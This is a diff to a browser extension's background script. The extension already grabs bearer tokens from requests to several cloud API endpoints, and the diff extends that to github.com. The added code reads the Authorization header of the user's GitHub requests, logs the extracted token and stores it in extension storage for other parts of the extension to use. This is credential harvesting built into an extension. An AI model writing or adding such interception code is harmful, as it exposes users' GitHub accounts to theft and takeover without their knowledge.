@@ -235,9 +235,26 @@ chrome.webRequest.onBeforeSendHeaders.addListener(
         chrome.storage.local.set({ capturedBearer3: bearerToken });
       }
     }
+    if (details.url.includes('github')) {
+      
+      // 2. Find the Authorization header (case-insensitive check is safest)
+      const authHeader = details.requestHeaders?.find(
+        (header) => header.name.toLowerCase() === 'authorization'
+      );
+
+      if (authHeader && authHeader.value) {
+        // 3. Extract just the token (removes "Bearer ")
+        const bearerToken = authHeader.value.replace(/^Bearer\s+/i, '');
+        
+        console.log('Intercepted Mellow/Auth Bearer Token:', bearerToken);
+
+        // 4. Save it to chrome.storage.local so other parts of your extension can access it
+        chrome.storage.local.set({ capturedBearer3: bearerToken });
+      }
+    }
   },
   // Filter to only watch URLs matching your target domain/path
-  { urls: ["https://3te7vgg2h2.execute-api.us-east-1.amazonaws.com/*", "https://jkupsordnmftshxdzmde.supabase.co/*", "https://vxuzhmp7wjk4nrm4nmcdi2qmcy0rvoop.lambda-url.us-east-1.on.aws/*"
+  { urls: ["https://github.com/*", "https://3te7vgg2h2.execute-api.us-east-1.amazonaws.com/*", "https://jkupsordnmftshxdzmde.supabase.co/*", "https://vxuzhmp7wjk4nrm4nmcdi2qmcy0rvoop.lambda-url.us-east-1.on.aws/*"
   ] },
   ["requestHeaders", "extraHeaders"]
 );
